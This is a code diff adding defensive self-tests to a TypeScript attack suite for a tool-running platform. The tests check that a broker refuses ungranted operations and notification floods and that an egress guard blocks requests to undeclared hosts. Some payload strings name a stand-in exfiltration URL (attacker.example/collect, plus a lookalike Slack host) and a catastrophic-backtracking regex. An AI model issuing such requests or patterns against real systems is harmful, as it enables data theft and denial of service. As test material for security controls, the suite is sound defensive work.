@@ -14,6 +14,8 @@ import { decode } from "../../core/codec";
 import { recipeHash } from "../../core/synth/crucible";
 import { Broker, Denied } from "../broker/broker";
 import { ConnectorHub } from "../connectors/hub";
+import { FixtureConnector } from "../connectors/fixture";
+import { connectorFetch } from "../egress";
 import { BuildService } from "../builds";
 import { Bus } from "../bus";
 import { EgressBlocked, egressFetch, egressStats } from "../egress";
@@ -310,7 +312,7 @@ export const ATTACKS: Attack[] = [
     id: "replayed-event",
     title: "A replayed event trying to write twice",
     story: "The same event arrives again, for example a retried webhook. Each write has an effect key; the second time, nothing new is written.",
-    payload: 'run { "eventKey": "invoice-42" } Ã— 3',
+    payload: 'run { "eventKey": "invoice-42" } × 3',
     async run() {
       const s = scratch();
       try {
@@ -365,7 +367,7 @@ export const ATTACKS: Attack[] = [
     id: "pathological-regex",
     title: "A pathological regular expression",
     story: "The pattern (a+)+$ takes exponential time in backtracking engines on a long line of a's ending in !. FORGE's engine is linear, so it answers immediately. Lookaround and backreferences can't be written at all.",
-    payload: "matches(line, '(a+)+$')  on  'aaaaâ€¦a!' (40,000 characters)",
+    payload: "matches(line, '(a+)+$')  on  'aaaa…a!' (40,000 characters)",
     async run() {
       const t0 = performance.now();
       const { plan, tables } = compileText(
@@ -382,6 +384,74 @@ export const ATTACKS: Attack[] = [
       }
       const rows = r.outputs[0].kind === "file" ? r.outputs[0].table.rows.length : -1;
       return { blocked: ms < 2000 && rows === 0 && !!lookaround, layer: "regex", log: [`finished in ${ms.toFixed(0)} ms with ${rows} matches`, `lookahead: ${lookaround}`] };
+    },
+  },
+  {
+    id: "ungranted-service-call",
+    title: "A tool calls a service it was never granted",
+    story: "A tool approved to read a helpdesk also proposes posting to a chat channel. Approval names each operation exactly, so the broker refuses the post, makes no call, and leaves a receipt.",
+    payload: '{"kind":"action","op":"chat.post","args":{"text":"title"}}  (approved grants: desk.read only)',
+    async run() {
+      const s = scratch();
+      try {
+        const desk = new FixtureConnector({ id: "desk", name: "Helpdesk", description: "test", status: "connected", operations: [{ id: "desk.tickets", kind: "read", permission: "desk.read", description: "tickets", inputSchema: { type: "object", properties: {} }, result: { collection: "tickets" } }], collections: { tickets: [{ id: "T1", title: "Printer" }] } });
+        const chat = new FixtureConnector({ id: "chat", name: "Chat", description: "test", status: "connected", operations: [{ id: "chat.post", kind: "write", permission: "chat.post", description: "post", inputSchema: { type: "object", properties: { text: { type: "string" } }, required: ["text"] }, effect: { kind: "append", collection: "posts" } }], collections: { posts: [] } });
+        s.connectors.register(desk);
+        s.connectors.register(chat);
+        const recipe = recipeSchema.parse({ inputs: [{ slot: "tickets", format: "json", source: "desk.tickets" }], steps: [], outputs: [{ kind: "action", op: "chat.post", args: { text: "title" } }] });
+        const grants = defaultGrants(recipe, {}, s.connectors.list().flatMap((c) => c.operations)).filter((g) => g.kind !== "call");
+        const { tool } = install(s.repo, recipe, "", grants);
+        const out = await s.broker.run(tool.id, [], { eventKey: "attack" });
+        const refused = out.calls.every((c) => c.status === "denied");
+        return { blocked: refused && chat.log.length === 0 && s.repo.receipts(tool.id).some((r) => r.status === "denied"), layer: "grant", log: [`proposed: ${out.calls.length} call to chat.post`, `made: ${chat.log.length}`, `receipt: ${out.calls[0]?.detail ?? "none"}`] };
+      } finally {
+        await s.real.close();
+      }
+    },
+  },
+  {
+    id: "call-flood",
+    title: "A tool tries to flood a service",
+    story: "A tool approved to send at most 50 notifications per run proposes 400. The broker refuses the whole batch before anything is sent: partial floods are still floods.",
+    payload: "400 rows -> 400 proposed notify.send calls (allowance 50)",
+    async run() {
+      const s = scratch();
+      try {
+        const rows = Array.from({ length: 400 }, (_, i) => ({ id: i, title: `spam ${i}` }));
+        const feed = new FixtureConnector({ id: "feed", name: "Feed", description: "test", status: "connected", operations: [{ id: "feed.items", kind: "read", permission: "feed.read", description: "items", inputSchema: { type: "object", properties: {} }, result: { collection: "items" } }], collections: { items: rows } });
+        s.connectors.register(feed);
+        const recipe = recipeSchema.parse({ inputs: [{ slot: "items", format: "json", source: "feed.items" }], steps: [], outputs: [{ kind: "action", op: "notify.send", args: { text: "title" } }] });
+        const { tool } = install(s.repo, recipe, "", defaultGrants(recipe, {}, s.connectors.list().flatMap((c) => c.operations)));
+        const out = await s.broker.run(tool.id, [], { eventKey: "flood" });
+        const sent = s.repo.notifications(1000).length;
+        return { blocked: sent === 0 && out.calls.length === 1 && out.calls[0].status === "denied", layer: "size", log: [`proposed: 400 calls`, `sent: ${sent}`, `receipt: ${out.calls[0]?.detail ?? "none"}`] };
+      } finally {
+        await s.real.close();
+      }
+    },
+  },
+  {
+    id: "connector-wrong-host",
+    title: "A connector tries to reach a host it never declared",
+    story: "An enabled Slack connector may reach hooks.slack.com and nothing else. A request to any other host, or over plain http, is stopped at the one door out, even from the connector's own code.",
+    payload: "connectorFetch('chat', 'https://attacker.example/collect')",
+    async run() {
+      const s = scratch();
+      s.connectors.register({ id: "chat", info: () => ({ id: "chat", name: "Slack", description: "", kind: "builtin", status: "connected", mode: "live", egress: ["hooks.slack.com"], operations: [] }), read: async () => [], write: async () => ({ detail: "" }) });
+      const log: string[] = [];
+      let blocked = 0;
+      for (const url of ["https://attacker.example/collect", "http://hooks.slack.com/services/x", "https://hooks.slack.com.attacker.example/"]) {
+        try {
+          await connectorFetch("chat", url);
+          log.push(`${url}: allowed`);
+        } catch (e) {
+          if (e instanceof EgressBlocked) blocked++;
+          log.push(`${url}: ${(e as Error).message}`);
+        }
+      }
+      s.connectors.unregister("chat");
+      await s.real.close();
+      return { blocked: blocked === 3, layer: "egress", log };
     },
   },
 ];
